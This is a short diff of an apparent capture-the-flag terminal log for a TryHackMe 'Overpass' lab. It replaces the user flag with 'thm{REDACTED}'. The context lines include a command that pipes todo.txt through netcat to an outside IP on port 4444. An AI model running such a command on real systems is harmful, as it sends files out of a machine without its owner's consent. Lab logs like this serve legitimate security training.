@@ -22,7 +22,7 @@ Last login: Sat Jun 27 04:45:40 2020 from 192.168.170.1
 ]0;james@overpass-prod: ~[01;32mjames@overpass-prod[00m:[01;34m~[00m$ ls
 todo.txt  user.txt
 ]0;james@overpass-prod: ~[01;32mjames@overpass-prod[00m:[01;34m~[00m$ cat user.txt
-thm{65c1aaf000506e56996822c6281e6bf7}
+thm{REDACTED}
 ]0;james@overpass-prod: ~[01;32mjames@overpass-prod[00m:[01;34m~[00m$ dd if=todo.yt[K[Ktxt status=progress | nc 10.8.61.245 4444
 0+1 records in
 0+1 records out
